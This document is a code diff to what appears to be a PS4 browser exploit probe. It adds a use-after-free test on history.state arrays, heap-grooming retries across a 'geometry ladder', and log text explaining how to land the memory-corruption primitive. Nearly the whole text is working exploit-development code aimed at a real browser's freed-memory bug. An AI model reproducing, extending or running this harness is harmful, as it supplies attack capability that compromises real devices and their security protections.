@@ -44,12 +44,12 @@
     Bump BUILD here and the script src in probe1404.html together. If the two
     ever disagree, the header shows it.
 */
-import { establishPrimitive } from "./core.js?v=r21";
-import { installWindowP, pairStatus } from "./mem.js?v=r21";
-import { int64 } from "./int64.js?v=r21";
-import { PS4 } from "./ps4_offsets.js?v=r21";
+import { establishPrimitive, attemptLadder } from "./core.js?v=r22";
+import { installWindowP, pairStatus } from "./mem.js?v=r22";
+import { int64 } from "./int64.js?v=r22";
+import { PS4 } from "./ps4_offsets.js?v=r22";
 
-const BUILD = "r21";
+const BUILD = "r22";
 
 /* ------------------------------------------------------------------ report */
 
@@ -802,6 +802,112 @@ async function main() {
     say("[0c] history round-trip skipped -- the diagnostics themselves prime the cache");
   }
 
+  /* -- stage 0e: does the state array keep pointing at freed memory? ----- */
+
+  if (params.get("alias") !== "0") {
+    say("");
+    say("[0e] does history.state's array keep pointing at a freed buffer?");
+
+    /*
+        Every round so far has assumed one property of this browser: that the
+        array history.state hands back can still reference memory which is
+        freed again while the array is live. That freed-then-refilled window
+        is the primitive. If this build copies instead, no drain, no slab and
+        no 44 MB groom can ever land it, and the length miss is the firmware
+        rather than the tuning.
+
+        The test needs no groom. Store a dense graph, read it, drop or replace
+        the stored state, then refill the heap with a value that cannot be
+        confused with a real element. If the array aliases the freed buffer,
+        its own elements turn into that value and say so.
+    */
+    const ALIAS_VALUE = 1337.25;
+    const aliasRun = function (how) {
+      const n = 0x10000;
+      const g = new Array(n);
+      for (let i = 0; i < n; i++) g[i] = i + 0.5;
+
+      history.replaceState(g, "");
+      const arr = history.state;
+      const probes = [0, 0x100, 0x8000, n - 1];
+      const before = probes.map(function (i) {
+        return arr[i];
+      });
+
+      if (how === "null") {
+        history.replaceState(null, "");
+      } else {
+        const small = new Array(8);
+        for (let i = 0; i < small.length; i++) small[i] = i;
+        history.replaceState(small, "");
+      }
+
+      const sizes = [0x1000, 0x8000, 0x10000, 0x20000];
+      const tank = [];
+      let hitAt = -1;
+      let hitSize = 0;
+      for (let s = 0; s < sizes.length; s++) {
+        for (let k = 0; k < 2; k++) {
+          const t = new Array(sizes[s]);
+          for (let i = 0; i < t.length; i++) t[i] = ALIAS_VALUE;
+          tank.push(t);
+          for (let p = 0; p < probes.length; p++) {
+            if (arr[probes[p]] === ALIAS_VALUE) {
+              hitAt = probes[p];
+              hitSize = sizes[s];
+              break;
+            }
+          }
+          if (hitAt >= 0) break;
+        }
+        if (hitAt >= 0) break;
+      }
+
+      const after = probes.map(function (i) {
+        return arr[i];
+      });
+      tank.length = 0;
+      return { before: before, after: after, hitAt: hitAt, hitSize: hitSize };
+    };
+
+    const fmt = function (v) {
+      return typeof v === "number" ? String(v) : String(v);
+    };
+
+    for (const how of ["null", "replace"]) {
+      let r = null;
+      try {
+        r = aliasRun(how);
+      } catch (e) {
+        say("    " + how.padEnd(8) + " threw: " + e.name + ": " + e.message);
+        continue;
+      }
+      say(
+        "    " +
+          how.padEnd(8) +
+          " before " + r.before.map(fmt).join(" / ") +
+          "  after " + r.after.map(fmt).join(" / "),
+      );
+      if (r.hitAt >= 0) {
+        say(
+          "             ALIASED at index " + r.hitAt +
+            " after a " + r.hitSize + "-slot refill",
+        );
+      }
+    }
+
+    say("");
+    say("    ALIASED anywhere above means the write-after-free window is still");
+    say("    open on this firmware and the primitive's premise holds: the miss");
+    say("    is the order the groom refills in, not the browser.");
+    say("    Both lines unchanged means the read is a copy. Then no geometry");
+    say("    can land stage 1 on this build.");
+
+    try {
+      history.replaceState(null, "");
+    } catch (e) {}
+  }
+
   /* -- stage 0d: how much room is actually left -------------------------- */
 
   let available = 0;
@@ -850,7 +956,10 @@ async function main() {
       "    available  " +
         mb(available) +
         (measured && available >= CAP ? "+" : "") +
-        (available >= NEED_BYTES ? "  -- room for one attempt" : "  -- NOT enough"),
+        (available >= NEED_BYTES
+          ? "  -- room for the first attempt; the ladder's lighter profiles need " +
+            mb(2573440)
+          : "  -- NOT enough"),
     );
 
     if (available < NEED_BYTES && params.get("force") !== "1") {
@@ -885,14 +994,21 @@ async function main() {
       next load starts from a heap that is no worse than the last.
       ?attempts=N raises it back, for a console known to be clean.
   */
+  const LADDER = attemptLadder();
   const ATTEMPTS = (function () {
     const q = parseInt(params.get("attempts") || "", 10);
     if (q > 0 && q <= 32) return q;
-    return 1;
+    return Math.max(1, Math.min(8, LADDER.length));
   })();
 
   say("");
   say("[1] building the primitive (this is the slow, loud part)");
+  say(
+    "    " + ATTEMPTS + " attempts, geometry ladder: " +
+      LADDER.slice(0, ATTEMPTS).map(function (n) {
+        return n === 0 ? "default" : "mem" + n;
+      }).join(" -> "),
+  );
   let carrier;
   let lastThrow = null;
   let lastCompositionMiss = null;
@@ -912,7 +1028,7 @@ async function main() {
           lastCompositionMiss = d;
         const keep =
           params.get("verbose") === "1" ||
-          /FAIL|ERROR|THREW|RETRY|ABORT|PASS|OK|MISS|MOVE|GIVE-UP|BARRIER|PLACEMENT|COMPOS/i.test(t);
+          /FAIL|ERROR|THREW|RETRY|ABORT|PASS|OK|MISS|MOVE|GIVE-UP|BARRIER|PLACEMENT|COMPOS|ATTEMPT-START/i.test(t);
         if (keep) {
           say("    " + t + (a != null ? " [" + a + "]" : "") + (d ? "  " + d : ""));
         }
@@ -944,8 +1060,9 @@ async function main() {
         if (got === 0x10000) {
           say("");
           say("    got 0x10000 is the graph that was stored, handed straight back.");
-          say("    Nothing reclaimed the buffer at all -- the groom never got near");
-          say("    it. That is the drain and slab sizes, not the graph.");
+          say("    Every attempt in this run rebuilt the 44.6 MB groom and every");
+          say("    one of them missed the same way. That is now a sweep of the");
+          say("    documented geometry, not one unlucky draw.");
         } else if (got === 0) {
           say("");
           say("    A length of zero means the read landed on zeroed memory: the");
@@ -959,9 +1076,10 @@ async function main() {
         }
       }
       say("");
-      say("    ?attempts=4 spends four tries in this same load. Each one rebuilds");
-      say("    the full groom, so the process carries the garbage from all four;");
-      say("    it is worth one run and not a habit.");
+      say("    ?attempts=N spends more tries in this same load. Each one rebuilds");
+      say("    the full groom, so the process carries the garbage from all of");
+      say("    them; eight draws is what the reference host asks for on the");
+      say("    firmware where this primitive is known to land.");
     } else if (lastThrow && /deserialize/i.test(lastThrow)) {
       /*
           The exception text this build was written to surface, and it names
@@ -1001,7 +1119,14 @@ async function main() {
       say("    once. Not a reboot -- the application going away is what frees");
       say("    the process.");
     }
-    verdict("PROBE-PRIMITIVE-FAIL", "the primitive did not land in " + ATTEMPTS + " attempts");
+    verdict(
+      "PROBE-PRIMITIVE-FAIL",
+      "the primitive did not land in " +
+        ATTEMPTS +
+        " attempts across " +
+        new Set(LADDER.slice(0, ATTEMPTS)).size +
+        " geometries",
+    );
     return;
   }
 
